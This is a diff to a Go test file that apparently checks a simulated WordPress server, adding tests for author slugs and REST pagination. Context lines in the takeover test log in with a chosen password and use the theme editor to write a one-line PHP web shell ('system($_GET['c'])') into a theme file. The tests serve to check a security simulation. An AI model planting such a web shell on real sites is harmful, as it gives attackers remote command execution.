@@ -56,7 +56,7 @@ func TestPermalinks(t *testing.T) {
 		t.Errorf("only %d addresses: %v", len(seen), seen)
 	}
 	s := newSite(b.d, false)
-	post, writer := s.posts()[0], s.writers()[0]
+	post, writer := s.posts()[0], nicename(s.writers()[0])
 	for from, to := range map[string]string{"/?author=1": "/author/" + writer + "/", "/?p=" + strconv.Itoa(post.id): post.path(), "/?page_id=2": s.posts()[2].path(), "/feed": "/feed/", "/?feed=rss2": "/feed/", "/author/" + writer: "/author/" + writer + "/"} {
 		if r := b.get(from); r.StatusCode != http.StatusMovedPermanently || r.Header.Get("Location") != origin+to {
 			t.Errorf("%s: %d %s, want %s", from, r.StatusCode, r.Header.Get("Location"), to)
@@ -69,6 +69,26 @@ func TestPermalinks(t *testing.T) {
 		b.check(b.get(p), 404, "rest_no_route")
 		b.check(b.do("POST", p, `{"requests":[]}`, "Content-Type", "application/json"), 207, `{"responses":[]}`)
 	}
+}
+
+// A name with a dot in it has none in an address, and only what is there has a second page.
+func TestWordPressNames(t *testing.T) {
+	b := wpWith(t, false)
+	for i := 0; !strings.Contains(newSite(b.d, false).writers()[1], "."); i++ {
+		if m := machine(fmt.Sprint("wordpress dot ", i), false); m.Story.HasOn("wordpress", 80) {
+			b = openAs(t, m, 80)
+		}
+	}
+	name := newSite(b.d, false).writers()[1]
+	slug := strings.ReplaceAll(name, ".", "-")
+	b.check(b.get("/wp-json/wp/v2/users/2"), 200, `"name":"`+name+`"`, `"slug":"`+slug+`"`, `\/author\/`+slug+`\/"`)
+	if to := b.check(b.get("/?author=2"), 301).Header.Get("Location"); to != "http://"+b.host+"/author/"+slug+"/" {
+		t.Error(to)
+	}
+	b.check(b.get("/author/"+slug+"/"), 200)
+	b.check(b.get("/author/"+name+"/"), 404)
+	b.check(b.get("/wp-json/wp/v2/media?page=2"), 200, "[]")
+	b.check(b.get("/wp-json/wp/v2/posts?page=2"), 400, "rest_post_invalid_page_number")
 }
 
 // batch is a batch of requests in which an address that is none puts the rest one place out, so the list of users is
@@ -163,6 +183,7 @@ func TestAddonsTakeover(t *testing.T) {
 	}
 	b.check(b.do("POST", "/wp-login.php", url.Values{"log": {who}, "pwd": {"Another!7"}}.Encode()), 200, "is incorrect")
 	in := b.check(b.do("POST", "/wp-login.php", url.Values{"log": {who}, "pwd": {"Chosen!7"}}.Encode()), 302).cookie("wordpress_logged_in_")
+	b.check(b.get("/wp-admin/", in...), 200, `{"root":"http:\/\/`+b.host+`\/wp-json\/","nonce":"`)
 	editor := b.check(b.get("/wp-admin/theme-editor.php?file=index.php", in...), 200, "get_header", `name="newcontent"`)
 	theme := regexp.MustCompile(`name="theme" value="([^"]+)"`).FindStringSubmatch(editor.body)
 	b.check(b.do("POST", "/wp-admin/theme-editor.php", url.Values{"action": {"update"}, "file": {"zq.php"}, "theme": {theme[1]}, "newcontent": {"<?php system($_GET['c']);"}}.Encode(), in...), 200, "File edited successfully.")
